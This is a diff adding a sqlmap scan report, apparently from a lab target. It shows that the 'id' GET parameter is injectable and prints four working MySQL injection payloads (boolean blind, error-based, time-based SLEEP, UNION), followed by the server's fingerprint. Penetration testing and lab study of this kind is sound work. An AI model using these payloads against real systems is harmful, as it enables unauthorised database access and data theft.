@@ -1,0 +1,22 @@
+sqlmap identified the following injection point(s) with a total of 62 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause (subquery - comment)
+    Payload: id=1' AND 7135=(SELECT (CASE WHEN (7135=7135) THEN 7135 ELSE (SELECT 3583 UNION SELECT 8147) END))-- -&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: id=1' AND EXTRACTVALUE(9849,CONCAT(0x5c,0x716b6a7a71,(SELECT (ELT(9849=9849,1))),0x7176707071)) AND 'gkVs'='gkVs&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 4089 FROM (SELECT(SLEEP(5)))LGiq) AND 'ixnU'='ixnU&Submit=Submit
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716b6a7a71,0x4e7a5759427963686e53414b4e4f70766d6f42725a4f594871566946757149495441766b444b745a,0x7176707071),NULL-- -&Submit=Submit
+---
+web server operating system: Linux Debian
+web application technology: Apache 2.4.68, PHP 8.5.9
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
